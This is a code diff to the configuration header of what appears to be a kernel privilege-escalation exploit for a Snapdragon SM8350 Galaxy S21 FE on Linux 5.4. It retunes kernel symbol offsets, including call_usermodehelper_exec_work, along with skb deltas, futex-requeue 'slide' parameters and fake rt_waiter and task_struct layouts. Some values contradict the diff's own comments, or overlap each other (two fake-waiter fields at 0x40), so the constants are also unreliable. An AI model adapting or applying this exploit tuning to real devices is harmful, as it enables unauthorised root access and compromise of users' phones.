@@ -87,7 +87,7 @@
 #define P0_KERNEL_PHYS_LOAD 0x80080000ULL
 #endif
 
-#define SKB_DATA_DELTA (-0x1000LL)   /* SM8350 5.4 QGKI: matches r12s (Galaxy S21 FE US) */
+#define SKB_DATA_DELTA (-0xe80LL)   /* SM8350 5.4 QGKI: matches r12s (Galaxy S21 FE US) */
 #define SKB_SEND_SIZE 0x8e80
 #define SKB_RECLAIM_SENDS 192          /* SM8350: matches r12s APP_SLIDE_RECLAIM_SENDS */
 #define APP_SLIDE_RECLAIM_SENDS 192
@@ -100,7 +100,7 @@
 #define SLIDE_LOCK_OWNER_VALUE 0ULL
 #define SLIDE_BANK_LOCK_OWNER_TASK 1
 // SKB_DATA_DELTA=-0x1000: pselect6 stack depth places stack_fds 3 words above rt_waiter
-#define SLIDE_PSELECT_WORD_SHIFT 3
+#define SLIDE_PSELECT_WORD_SHIFT 0
 #define SLIDE_WAIT_NSEC 2000000000L
 #define SLIDE_REQUEUE_ARM_USEC 20000
 #define SLIDE_USE_FAKE_TASK 1
@@ -136,7 +136,7 @@
 
 #if defined(APP_PAYLOAD) && APP_PAYLOAD
 #define ROUTE_WAIT_SECONDS 8
-#define SLIDE_KSNITCH_APPENDED_FUTEXES 8192
+#define SLIDE_KSNITCH_APPENDED_FUTEXES 2048
 #define SLIDE_KSNITCH_REPEAT_MEASUREMENT 64
 #define SLIDE_KSNITCH_AVERAGE 8
 #define SLIDE_BANK_SLOTS 4
@@ -207,7 +207,7 @@
 #define ANON_PIPE_BUF_OPS_OFF             0x0241c538ULL
 #define SYSTEM_UNBOUND_WQ_OFF             0x02befa48ULL
 // CFI-mangled: call_usermodehelper_exec_work$69c67dc028e7ce7f580c02eb69a0e941
-#define CALL_USERMODEHELPER_EXEC_WORK_OFF 0x0029e0ccULL
+#define CALL_USERMODEHELPER_EXEC_WORK_OFF 0x01743970ULL
 
 // ── ashmem file operations ───────────────────────────────────────────────────
 #define ASHMEM_FOPS_OFF           0x023f3c60ULL
@@ -299,10 +299,10 @@
 #define FAKE_WAITER_TASK_OFF          0x30
 #define FAKE_WAITER_LOCK_OFF          0x38
 #define FAKE_WAITER_WAKE_STATE_OFF    0x40
-#define FAKE_WAITER_PRIO_OFF          0x44
+#define FAKE_WAITER_PRIO_OFF          0x40
 #define FAKE_WAITER_DEADLINE_OFF      0x48
-#define FAKE_WAITER_WW_CTX_OFF        0x50
-#define FAKE_WAITER_LAYOUT_SIZE       0x58
+#define FAKE_WAITER_WW_CTX_OFF        0x50  // Not used in legacy
+#define FAKE_WAITER_LAYOUT_SIZE       0x50
 
 // ── Fake task offsets (5.4 arm64 task_struct) ────────────────────────────────
 #define FAKE_TASK_USAGE_OFF       0x38
